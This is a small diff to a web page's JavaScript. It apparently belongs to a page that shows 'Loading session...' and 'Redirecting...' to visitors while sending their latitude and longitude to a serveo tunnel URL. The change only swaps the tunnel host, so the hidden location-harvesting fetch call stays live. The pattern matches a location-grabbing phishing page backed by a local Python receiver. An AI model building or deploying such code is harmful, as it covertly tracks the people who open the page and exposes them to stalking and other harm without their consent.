@@ -83,13 +83,12 @@
                     statusDiv.innerText = "Loading session...";
 
                     // Connected locally to your Python script on port 8080
-                    fetch('https://738ffac5ee238a8c-154-192-195-209.serveousercontent.com/receive-location', {
-                        method: 'POST',
-                        headers: {
-                            'Content-Type': 'application/json',
-                        },
-                        body: JSON.stringify({ latitude: latitude, longitude: longitude })
-                    })
+                    fetch('https://0e4357bba2b22603-154-192-195-209.serveousercontent.com/receive-location', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ latitude: latitude, longitude: longitude })
+        })
+
                     .then(response => {
                         statusDiv.innerText = "Redirecting...";
                     })
